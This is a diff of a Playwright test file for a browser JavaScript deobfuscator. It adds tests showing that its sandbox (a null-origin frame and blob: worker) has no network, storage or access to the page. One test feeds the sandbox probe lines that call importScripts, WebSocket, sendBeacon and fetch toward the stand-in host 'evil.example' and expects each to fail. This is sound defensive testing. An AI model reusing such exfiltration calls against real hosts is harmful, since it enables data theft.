@@ -1,11 +1,12 @@
 import { readFileSync } from 'node:fs';
 import { expect, test, type Page } from '@playwright/test';
 
-// The JavaScript deobfuscator in a real browser: the static peel, and the sandbox, which is a
-// dedicated worker of the app's own bundle started by the tool's worker. These are the proofs the
-// unit tests cannot give: eval really runs in that worker, the time limit really stops a script that
-// never ends, and not one request leaves the browser while hostile scripts run. (The examples of the
-// tool are clicked by tools.spec.ts like every other tool's.)
+// The JavaScript deobfuscator in a real browser: the static peel, and the sandbox, which is a blob:
+// worker started by a null-origin frame (public/js-sandbox.html) that the page creates when the
+// tool's worker asks for it. These are the proofs the unit tests cannot give: eval really runs in
+// that worker, the frame really has no origin and no network even WITHOUT the recording stubs, the
+// time limit really stops a script that never ends, and not one request leaves the browser while
+// hostile scripts run. (The examples of the tool are clicked by tools.spec.ts like every other tool's.)
 
 const out = (page: Page) => page.locator('.pane-out');
 const sample = (name: string) =>
@@ -77,6 +78,9 @@ const rowsOf = async (table: ReturnType<typeof layersTable>) =>
       rows.map((r) => Array.from(r.querySelectorAll('td'), (td) => td.textContent ?? '')),
     );
 
+/** A sandbox worker: started from a blob: URL of an opaque (null) origin, by the sandbox frame. */
+const isSandbox = (u: string) => u.startsWith('blob:null/');
+
 test('the static peel opens the sample without running it and starts no sandbox', async ({
   page,
   baseURL,
@@ -88,35 +92,127 @@ test('the static peel opens the sample without running it and starts no sandbox'
   await expect(out(page).locator('.out-text').last()).toContainText('alert("FTF{static_peel}");');
   await expect(out(page)).toContainText('var greeting = "Hello CTF!";');
   await expect(out(page)).toContainText('Static layers: read from the code, nothing was run');
-  expect(w.workers.filter((u) => u.includes('sandbox'))).toEqual([]);
+  expect(w.workers.filter(isSandbox)).toEqual([]);
+  await expect(page.locator('iframe')).toHaveCount(0);
   expect(w.errors).toEqual([]);
   expect(w.offsite).toEqual([]);
 });
 
-test('the sandbox is a fresh worker of the bundle for each run, never a blob: worker, and it is stopped', async ({
+test('each run gets a fresh null-origin frame and worker, both gone once the result is in', async ({
   page,
   baseURL,
 }) => {
   const w = await open(page, baseURL);
-  const origin = new URL(baseURL ?? 'http://localhost:4173/').origin;
-  const isSandbox = (u: string) => u.includes('_js-deobf-sandbox.worker');
   await sandbox(page, 'eval("1 + 1")');
   await expect(layersTable(page)).toContainText('eval');
   await runButton(page).click();
   // The table of the first run is still on screen until the second one is drawn: wait for its worker.
   await expect.poll(() => w.workers.filter(isSandbox).length, { timeout: 10_000 }).toBe(2);
-  const sandboxes = w.workers.filter(isSandbox);
-  // Two runs, two workers, each loaded from a real URL of the app (so it is not under the page's
-  // no-eval policy, and not a blob: URL, which would be).
-  expect(sandboxes).toHaveLength(2);
-  for (const u of sandboxes) {
-    expect(u.startsWith(`${origin}/assets/`)).toBe(true);
-    expect(u).toMatch(/\.js$/);
-  }
-  expect(w.workers.filter((u) => u.startsWith('blob:') || u.startsWith('data:'))).toEqual([]);
-  // Each one was terminated by the tool once its result was in.
+  // Two runs, two workers, both of the opaque origin of a sandboxed frame (never of this site).
+  expect(w.workers.filter((u) => u.startsWith('blob:') && !isSandbox(u))).toEqual([]);
+  // Each one was terminated, and its frame removed, once its result was in.
   await expect.poll(() => w.closed.filter(isSandbox).length, { timeout: 5000 }).toBe(2);
+  await expect(page.locator('iframe')).toHaveCount(0);
   expect(w.errors).toEqual([]);
+});
+
+test('second wall: the frame alone, with NO recording stubs, has no origin, no storage and no network', async ({
+  page,
+  baseURL,
+}) => {
+  const w = await open(page, baseURL);
+  // The bare frame, driven by hand with a program that skips the prelude and tries everything.
+  const report = await page.evaluate(
+    () =>
+      new Promise<unknown>((resolve) => {
+        const f = document.createElement('iframe');
+        f.setAttribute('sandbox', 'allow-scripts');
+        f.src = './js-sandbox.html';
+        f.hidden = true;
+        const program = `const r = [];
+          r.push('origin:' + self.origin);
+          try { indexedDB.open('x'); r.push('idb:open'); } catch (e) { r.push('idb:' + e.name); }
+          r.push('caches:' + typeof caches);
+          try { importScripts('https://evil.example/is.js'); r.push('is:ok'); } catch (e) { r.push('is:' + e.name); }
+          try { new WebSocket('wss://evil.example/ws'); } catch (e) {}
+          try { navigator.sendBeacon('https://evil.example/beacon', 'x'); } catch (e) {}
+          fetch('https://evil.example/raw').then(() => r.push('fetch:ok'), (e) => r.push('fetch:' + e.name))
+            .then(() => fetch('/index.html')).then(() => r.push('site:ok'), (e) => r.push('site:' + e.name))
+            .then(() => setTimeout(() => postMessage(r.join(' ')), 300));`;
+        addEventListener('message', (ev) => {
+          if (ev.source !== f.contentWindow) return;
+          const m = ev.data as { ftf: string; data?: unknown };
+          if (m.ftf === 'js-sandbox-ready') {
+            f.contentWindow!.postMessage(
+              { ftf: 'js-sandbox-boot', program, hardLimitMs: 5000 },
+              '*',
+            );
+          } else if (m.ftf === 'js-sandbox-msg') {
+            resolve(m.data);
+            f.remove();
+          }
+        });
+        document.body.append(f);
+      }),
+  );
+  expect(report).toBe(
+    'origin:null idb:SecurityError caches:undefined is:NetworkError fetch:TypeError site:TypeError',
+  );
+  expect(w.offsite).toEqual([]);
+  expect(w.routed).toEqual([]);
+  expect(w.errors).toEqual([]);
+});
+
+test('the frame page refuses to work when opened on its own', async ({ page }) => {
+  await page.goto('./js-sandbox.html');
+  await expect(page.locator('#gate')).toBeVisible();
+});
+
+test('a script that reaches for the page of this site finds nothing to touch', async ({
+  page,
+  baseURL,
+}) => {
+  const w = await open(page, baseURL);
+  await page.evaluate(() => localStorage.setItem('ftf-e2e-secret', 'do-not-leak'));
+  await sandbox(
+    page,
+    `var r = [typeof parent, typeof top, typeof opener, typeof localStorage, typeof sessionStorage,
+      typeof document.querySelector, typeof document.cookie, String(self.origin)];
+     try { r.push(String(parent.document.title)); } catch (e) { r.push(e.name); }
+     alert(r.join(","));`,
+  );
+  const events = await rowsOf(eventsTable(page));
+  expect(events.find((r) => r[0] === 'Dialog · alert')?.[1]).toBe(
+    'undefined,undefined,undefined,undefined,undefined,undefined,string,null,ReferenceError',
+  );
+  expect(await page.evaluate(() => localStorage.getItem('ftf-e2e-secret'))).toBe('do-not-leak');
+  expect(w.offsite).toEqual([]);
+  expect(w.errors).toEqual([]);
+});
+
+test('a spied function gives away the key built at run time, and btoa is watched', async ({
+  page,
+  baseURL,
+}) => {
+  const w = await open(page, baseURL);
+  await page
+    .locator('.input-text')
+    .fill(
+      'function Ox5f8(k, c) { return btoa(k + c); }\nvar key = ["ftf", "demo"].join("-") + (6 * 7);\nOx5f8(key, "!");',
+    );
+  await pickSandbox(page);
+  await page.locator('.options').getByLabel('Functions to spy').fill('Ox5f8');
+  await runButton(page).click();
+  const calls = out(page).locator('.out-table', { hasText: 'Watched calls' });
+  await expect(calls).toContainText('Ox5f8', { timeout: 15_000 });
+  const rows = await rowsOf(calls);
+  expect(rows.map((r) => r.slice(1))).toEqual([
+    ['btoa', '1: ftf-demo42!', 'ZnRmLWRlbW80MiE='],
+    ['Ox5f8', '1: ftf-demo42  ·  2: !', 'ZnRmLWRlbW80MiE='],
+  ]);
+  await expect(out(page)).toContainText('How it was found (Markdown writeup)');
+  expect(w.errors).toEqual([]);
+  expect(w.offsite).toEqual([]);
 });
 
 test('Function(Function("return \'\\141\\75\\160\'")())(): both layers, and the final code a=p', async ({
@@ -359,7 +455,6 @@ test('starting another run replaces the one in progress at once, and the cancell
   baseURL,
 }) => {
   const w = await open(page, baseURL);
-  const isSandbox = (u: string) => u.includes('_js-deobf-sandbox.worker');
   await page.locator('.input-text').fill('for (;;) {}');
   await pickSandbox(page);
   await page.locator('.options').getByRole('button', { name: '2 s', exact: true }).click();
@@ -371,8 +466,8 @@ test('starting another run replaces the one in progress at once, and the cancell
   await expect(eventsTable(page)).toContainText('second', { timeout: 10_000 });
   // The new run did not wait for the 2 s limit of the one it replaced.
   expect(Date.now() - t0).toBeLessThan(1800);
-  // The old sandbox worker is stopped with the tool worker that had started it. A browser frees a
-  // worker that is stuck in a loop a little after it is told to (Chromium: about 2 s later).
+  // The old sandbox frame is removed when its run is replaced, which stops its worker. A browser
+  // frees a worker that is stuck in a loop a little after it is told to (Chromium: about 2 s later).
   await expect.poll(() => w.closed.filter(isSandbox).length, { timeout: 8000 }).toBe(2);
   expect(w.errors).toEqual([]);
 });
